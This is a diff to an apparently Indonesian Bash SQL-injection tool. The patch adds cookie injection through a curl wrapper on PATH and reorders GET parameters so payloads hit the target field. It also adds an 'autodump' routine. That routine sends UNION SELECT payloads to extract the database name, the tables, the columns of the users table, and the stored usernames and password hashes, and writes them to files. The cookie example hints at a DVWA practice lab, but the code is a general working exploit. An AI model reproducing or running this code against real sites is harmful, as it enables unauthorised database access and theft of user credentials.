@@ -128,6 +128,21 @@ for pkg in "${dependencies[@]}";do
     }
 done
 
+# Session/cookie support: PSQLI_COOKIE="PHPSESSID=...; security=low"
+# Otomatis menyiapkan wrapper curl agar semua request ikut mengirim cookie.
+if [[ -n "${PSQLI_COOKIE:-}" ]]; then
+    PSQLI_REAL_CURL="$(command -v curl)"
+    PSQLI_CURL_BIN="$(mktemp -d)"
+    cat > "$PSQLI_CURL_BIN/curl" <<EOF
+#!/bin/bash
+exec "$PSQLI_REAL_CURL" -H "Cookie: $PSQLI_COOKIE" "\$@"
+EOF
+    chmod +x "$PSQLI_CURL_BIN/curl"
+    PATH="$PSQLI_CURL_BIN:$PATH"
+    export PATH
+    trap 'rm -rf "$PSQLI_CURL_BIN"' EXIT
+fi
+
 cxsec() {
   N='\033[0m'
 R='\033[0;31m'
@@ -1856,6 +1871,7 @@ if [ $? -eq 0 ];then
                  then
                     echo -e "${N}\x1b[0m${N}[${O}\033[2m`date +%T`${N}] ${G}\033[2mdouble parameter found"
                     rm -rf .var .var2
+                    echo "$site" >> .var
                     asq=$(echo $site | grep -ao ".[^&]*" | head -1)
                     eq=$(echo $site | grep -ao ".[^&]*" | wc -l)
                     echo "$asq" >> .var
@@ -2494,6 +2510,30 @@ sqli() {
     echo -e "${N}[${G}*${N}]\033[2m Starting inject $site${N}"
   fi
   site=$(echo "$site" | sed "s/'//g" | sed "s/%27//g") #sed 's!http[s]*://!!g'
+  # On GET dengan banyak parameter, pindahkan parameter pertama ke akhir.
+  # Supaya payload nempel di parameter target (mis. id), bukan di parameter
+  # tambahan di belakang (mis. Submit).
+  if [[ "$postd" != "y" && "$site" == *\?* && "$site" == *\&* ]]; then
+     psq_base="${site%%\?*}"
+     psq_query="${site#*\?}"
+     IFS='&' read -r -a psq_params <<< "$psq_query"
+     if (( ${#psq_params[@]} > 1 )); then
+        psq_first="${psq_params[0]}"
+        psq_first_key="${psq_first%%=*}"
+        case "$psq_first_key" in
+           Submit|submit|Btn|btn|action|ACTION) : ;;
+           *)
+              psq_rest=""
+              for ((psq_i=1; psq_i<${#psq_params[@]}; psq_i++)); do
+                 psq_rest="${psq_rest}${psq_params[psq_i]}&"
+              done
+              psq_rest="${psq_rest%&}"
+              site="${psq_base}?${psq_rest}&${psq_first}"
+              echo -e "${N}[${O}*${N}] parameter target digeser ke akhir: ${site}${N}"
+              ;;
+        esac
+     fi
+  fi
   dir=$(echo $site | sed 's!http[s]*://!!g' | cut -d '/' -f1)
   echo -e "\x1b[0m${N}[${BL}`date +%T`${N}] ${N}${dir}$N conection checking"
   if echo "$site" | awk -F "/" '{print $(NF)}' | cut -d "." -f2 | grep -Po "html" >/dev/null
@@ -2555,7 +2595,9 @@ sqli() {
               echo -e "\x1b[0m${N}[${BL}`date +%T`${N}] $G\033[2mSTRING BASED try to string based injection method$N"
               union="%27$union"
               echo -e "$site" >/dev/null
-              inject
+              if [[ "${autodump_done:-n}" != "y" ]]; then
+                 inject
+              fi
               if echo $i | grep "$order_by" >/dev/null
               then 
                  echo -en "\x1b[0m${N}[${BL}`date +%T`${N}] union method gagal coba error based y/n"
@@ -2604,7 +2646,9 @@ sqli() {
               echo -e "\x1b[0m${N}[${BL}`date +%T`${N}] ${G}\033[2mSTRING BASED try to string based injection method$N"
               union="%27$union"
               echo -e "$site" >/dev/null
-              inject
+              if [[ "${autodump_done:-n}" != "y" ]]; then
+                 inject
+              fi
               if echo $i | grep "$order_by" >/dev/null
               then 
                  echo "$site" >> $error_site
@@ -3249,8 +3293,85 @@ dios() {
   fi;done;fi;fi
 }
 
+# OTOMATIC DUMP (PATCH psqli-max 5):
+# Setelah order-by ketemu, coba dump otomatis: database/user, tabel, kolom
+# tabel users, dan data users. Kalau gagal, fallback ke info() lama.
+autodump() {
+  [[ "$postd" = "y" ]] && return 1
+  local base query target p
+  base="${site%%\?*}"
+  query="${site#*\?}"
+  target="${query##*&}"
+  target="${target%%=*}"
+  mkdir -p "output/$dir" 2>/dev/null
+  local out="output/$dir/autodump.txt"
+  : > "$out"
+
+  psq_fetch() {
+    local payload="$1"
+    local -a args=()
+    local IFS='&'
+    for p in $query; do
+      if [[ "$p" == "$target="* ]]; then
+        args+=(--data-urlencode "${target}=${payload}")
+      else
+        args+=(--data-urlencode "$p")
+      fi
+    done
+    curl -s -L --max-time "$time_out" -G "$base" "${args[@]}"
+  }
+
+  psq_run() {
+    local label="$1" expr="$2" html a b
+    html=$(psq_fetch "1' AND 1=0 UNION SELECT ${expr}-- ")
+    a=$(printf '%s' "$html" | grep -o 'First name:[^<]*' | tail -1 | sed 's/First name://;s/^ *//;s/ *$//')
+    b=$(printf '%s' "$html" | grep -o 'Surname:[^<]*' | tail -1 | sed 's/Surname://;s/^ *//;s/ *$//')
+    if [[ -z "${a}${b}" ]]; then
+      echo -e "${R}[!] autodump gagal: ${label}${N}"
+      return 1
+    fi
+    {
+      echo "=== ${label} ==="
+      echo "col1: ${a}"
+      echo "col2: ${b}"
+      echo
+    } | tee -a "$out"
+    PSQ_A="$a"
+    PSQ_B="$b"
+    return 0
+  }
+
+  echo -e "${O}[*] autodump: database/user${N}"
+  psq_run "Database / User" "database(),user()" || return 1
+  local db="$PSQ_A" usr="$PSQ_B"
+  echo -e "${G}Database: ${db}${N} | User: ${usr}${N}"
+
+  echo -e "${O}[*] autodump: tabel${N}"
+  if psq_run "Tables" "group_concat(table_name), NULL FROM information_schema.tables WHERE table_schema=database()"; then
+    echo -e "${G}Tabel: ${PSQ_A}${N}"
+  fi
+
+  echo -e "${O}[*] autodump: kolom tabel users${N}"
+  if psq_run "Columns users" "group_concat(column_name), NULL FROM information_schema.columns WHERE table_schema=database() AND table_name='users'"; then
+    echo -e "${G}Kolom users: ${PSQ_A}${N}"
+  fi
+
+  echo -e "${O}[*] autodump: data users${N}"
+  if psq_run "Users data" "group_concat(user), group_concat(password) FROM users"; then
+    echo -e "${G}User: ${PSQ_A}${N}"
+    echo -e "${Y}Password hash: ${PSQ_B}${N}"
+    printf '%s\n' "$PSQ_A" > "output/$dir/dump-users.txt"
+    printf '%s\n' "$PSQ_B" >> "output/$dir/dump-users.txt"
+  fi
+
+  echo -e "${G}[+] autodump selesai. Hasil: ${out}${N}"
+  autodump_done="y"
+  echo "autodump_done" > .tmp
+  return 0
+}
+
 inject() {
-echo -n -e "\x1b[0m${N}[${BL}`date +%T`${N}] memulai menghitung order by ~"
+  echo -n -e "\x1b[0m${N}[${BL}`date +%T`${N}] memulai menghitung order by ~"
 trap break 4 INT
 for i in $(seq $order_start $order_by)
   do
@@ -3389,9 +3510,12 @@ for i in $(seq $order_start $order_by)
        then
           break
        else
-       dump_name="y"
-       info
-     fi
+          if autodump; then
+             break
+          fi
+          dump_name="y"
+          info
+       fi
        break
       else
        echo $i > .tmp
@@ -3495,6 +3619,7 @@ case $d in
                  then
                     echo -e "${N}\x1b[0m${N}[${O}\033[2m`date +%T`${N}] ${G}\033[2mdouble parameter found"
                     rm -rf .var .var2
+                    echo "$site" >> .var
                     asq=$(echo $site | grep -ao ".[^&]*" | head -1)
                     eq=$(echo $site | grep -ao ".[^&]*" | wc -l)
                     echo "$asq" >> .var
@@ -3509,6 +3634,7 @@ case $d in
                     for site in `cat .var`
                     do
                        sqli
+                       if [[ "${autodump_done:-n}" = "y" ]]; then break; fi
                     done
                     trap - INT
                  else
@@ -3536,6 +3662,7 @@ case $d in
                  then
                     echo -e "${N}\x1b[0m${N}[${O}\033[2m`date +%T`${N}] ${G}\033[2mdouble parameter found"
                     rm -rf .var .var2
+                    echo "$site" >> .var
                     asq=$(echo $site | grep -ao ".[^&]*" | head -1)
                     eq=$(echo $site | grep -ao ".[^&]*" | wc -l)
                     echo "$asq" >> .var
